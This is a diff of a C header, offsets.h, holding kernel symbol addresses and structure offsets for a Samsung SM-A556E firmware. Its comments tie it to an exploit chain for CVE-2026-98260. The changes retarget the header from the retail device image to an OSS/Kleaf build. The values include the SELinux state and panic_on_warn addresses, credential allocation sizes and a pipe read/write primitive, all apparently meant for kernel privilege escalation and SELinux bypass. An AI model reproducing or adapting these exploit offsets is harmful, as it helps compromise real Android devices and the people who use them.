@@ -2,10 +2,8 @@
  * offsets.h -- SM-A556E (a55x / S5E8845), firmware A556EXXUIEZJ1,
  * kernel 6.1.162-android14-11.
  *
- * Default values target the retail A556EXXUIEZJ1 device image (the tested
- * CVE-2026-98260 chain).  The OSS/Kleaf build produced from
- * reference/a556e_defconfig differs by +0x40 for a few data symbols;
- * define A556_OSS_KERNEL (make VARIANT=oss) to use that build.
+ * All values target the A556EXXUIEZJ1 OSS/Kleaf build produced from
+ * reference/a556e_defconfig.  There is no retail-device fallback.
  *
  * References:
  *   reference/a556e_defconfig          exact kernel .config
@@ -20,7 +18,8 @@
 #define PAGE 4096UL
 
 /* do_timer_create+0xa8: return address kmem_cache_alloc(posix_timers_cache).
- * Disasm EZJ1: bl kmem_cache_alloc @ ffffffc008194efc -> return ...4f00. */
+ * Disasm of the OSS/Kleaf build: bl kmem_cache_alloc @ ffffffc008194efc
+ * -> return ...4f00. */
 #define STATIC_TIMER_SITE 0xffffffc008194f00ULL
 #define TIMER_SITE_LOW21 0x194f00ULL
 #define TIMER_ALLOC 0x108ULL
@@ -29,7 +28,7 @@
 #define CRED_REQ 0xb0ULL
 #define CRED_ALLOC 0xc0ULL
 
-/* Link-time symbol addresses (symtab device). */
+/* Link-time symbol addresses (OSS/Kleaf System.map). */
 #define SELINUX_STATE_STATIC 0xffffffc00a5c9318ULL
 #define PANIC_ON_WARN_STATIC 0xffffffc00a2cac08ULL
 /* Zero 8 byte di state-7 agar field "initialized" (+2) tidak ikut lenyap. */
@@ -124,13 +123,8 @@ struct umh_subprocess_info
 #define OFF_TASK_LOGINUID 0x8F8ULL
 
 /* pipe read/write primitive. pipe_inode_info.bufs @0xa8, pipe_buffer size 0x28.
- * Retail A556EXXUIEZJ1 device image : ...d190 (default, tested chain).
- * OSS/Kleaf build from our config  : ...d1d0 (A556_OSS_KERNEL). */
-#ifdef A556_OSS_KERNEL
+ * A556EXXUIEZJ1 OSS/Kleaf build from reference/a556e_defconfig. */
 #define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00920d1d0ULL
-#else
-#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00920d190ULL
-#endif
 #define VMEMMAP_BASE 0xfffffffe00000000ULL
 #define MEMSTART_ADDR 0x80000000ULL
 #define STRUCT_PAGE_SIZE 0x40ULL
